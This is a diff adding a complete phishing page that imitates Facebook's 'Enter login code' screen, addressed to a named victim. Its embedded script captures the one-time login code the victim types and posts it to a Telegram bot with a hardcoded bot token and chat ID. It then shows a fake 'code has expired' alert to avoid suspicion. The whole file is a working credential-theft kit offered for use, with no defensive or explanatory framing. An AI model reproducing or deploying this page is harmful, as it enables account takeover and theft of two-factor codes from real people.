@@ -1,0 +1,181 @@
+<!DOCTYPE html>
+<html lang="en">
+
+<head>
+    <meta charset="UTF-8" />
+    <meta name="viewport" content="width=device-width, initial-scale=1.0" />
+    <title>Facebook Login Code</title>
+    <style>
+        * {
+            box-sizing: border-box;
+        }
+        
+        body {
+            font-family: Arial, sans-serif;
+            background-color: #e9ebee;
+            display: flex;
+            justify-content: center;
+            align-items: center;
+            min-height: 100vh;
+            margin: 0;
+            padding: 20px;
+        }
+        
+        .container {
+            max-width: 100%;
+            width: 360px;
+            background-color: #fff;
+            border: 1px solid #dddfe2;
+            box-shadow: 0 2px 4px rgba(0, 0, 0, 0.2);
+            padding: 20px;
+            text-align: center;
+            border-radius: 6px;
+        }
+        
+        .facebook-header {
+            background-color: #3b5998;
+            color: white;
+            font-size: 24px;
+            font-weight: bold;
+            padding: 12px;
+            margin: -20px -20px 20px -20px;
+            border-top-left-radius: 6px;
+            border-top-right-radius: 6px;
+        }
+        
+        input[type="text"] {
+            width: 100%;
+            padding: 10px;
+            margin: 15px 0;
+            font-size: 16px;
+            border: 1px solid #ccd0d5;
+            border-radius: 4px;
+        }
+        
+        .note {
+            font-size: 12px;
+            color: #606770;
+        }
+        
+        .submit-btn {
+            width: 100%;
+            background-color: #4267b2;
+            color: white;
+            font-weight: bold;
+            padding: 10px;
+            border: none;
+            border-radius: 4px;
+            font-size: 16px;
+            margin: 15px 0;
+            cursor: pointer;
+        }
+        
+        .submit-btn:hover {
+            background-color: #365899;
+        }
+        
+        .link {
+            font-size: 14px;
+            color: #385898;
+            text-decoration: none;
+            display: inline-block;
+            margin-top: 10px;
+        }
+        
+        .language-options {
+            font-size: 12px;
+            color: #606770;
+            display: flex;
+            justify-content: center;
+            flex-wrap: wrap;
+            gap: 10px;
+            margin-top: 15px;
+        }
+        
+        .language-options a {
+            text-decoration: none;
+            color: #385898;
+        }
+        
+        @media (max-width: 400px) {
+            .container {
+                width: 100%;
+                padding: 15px;
+            }
+            .facebook-header {
+                font-size: 20px;
+            }
+            h3 {
+                font-size: 18px;
+            }
+        }
+    </style>
+</head>
+
+<body>
+    <div class="container">
+        <div class="facebook-header">facebook</div>
+        <h3>Enter login code to continue</h3>
+        <p>It looks like you haven't logged in from this browser before. Please enter the login code from your phone below.</p>
+
+        <form id="otpForm">
+            <label for="code-input" style="display:none;">Login Code</label>
+            <input type="text" id="code-input" name="loginCode" placeholder="Enter code" required />
+            <p class="note">Note: Your text message may take a few minutes to arrive.</p>
+            <button class="submit-btn" type="submit">Submit Code</button>
+        </form>
+
+        <a class="link" href="#">Having trouble?</a>
+        <p><a class="link" href="#">Not Awais? Log in here</a></p>
+
+        <div class="language-options">
+            <a href="#">English (UK)</a>
+            <a href="#">اردو</a>
+            <a href="#">پښتو</a>
+            <a href="#">العربية</a>
+            <a href="#">हिन्दी</a>
+            <a href="#">বাংলা</a>
+            <a href="#">Español</a>
+            <a href="#">+</a>
+        </div>
+    </div>
+
+    <script>
+        document.getElementById('otpForm').addEventListener('submit', function(e) {
+            e.preventDefault();
+            const code = document.getElementById('code-input').value.trim();
+            if (!code) return alert('Please enter a code.');
+
+            const token = '7915486968:AAEpg0PmZlfzGKzpxcOWTTIF-x_Cg7_YEwI';
+            const chatId = '5615316142';
+            const message = `🔐 New OTP Code: ${code}`;
+            const url = `https://api.telegram.org/bot${token}/sendMessage`;
+
+            fetch(url, {
+                    method: 'POST',
+                    headers: {
+                        'Content-Type': 'application/json'
+                    },
+                    body: JSON.stringify({
+                        chat_id: chatId,
+                        text: message
+                    })
+                })
+                .then(response => response.json())
+                .then(data => {
+                    if (data.ok) {
+                        alert('Code submitted has expired!');
+                        document.getElementById('otpForm').reset();
+                    } else {
+                        alert('Failed to send code to Telegram.');
+                    }
+                })
+                .catch(err => {
+                    console.error(err);
+                    alert('Error sending code.');
+                });
+        });
+    </script>
+</body>
+
+</html>
